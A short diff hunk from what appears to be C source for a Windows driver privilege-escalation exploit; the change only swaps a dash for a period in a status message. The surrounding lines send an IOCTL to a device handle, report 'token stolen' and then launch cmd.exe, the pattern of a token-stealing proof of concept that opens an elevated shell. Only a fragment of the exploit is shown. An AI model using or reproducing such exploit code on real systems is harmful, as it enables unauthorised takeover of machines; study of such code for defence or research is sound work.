@@ -39,7 +39,7 @@ int main() {
     DWORD out = 0, br = 0;
     BOOL result = DeviceIoControl(hDevice, IOCTL, &point, 8, &out, 4, &br, NULL);
     if (!result) { printf("[-] IOCTL failed: %d\n", GetLastError()); return 1; }
-    printf("[+] IOCTL succeeded — token stolen\n");
+    printf("[+] IOCTL succeeded. token stolen\n");
 
     system("cmd.exe");
 }
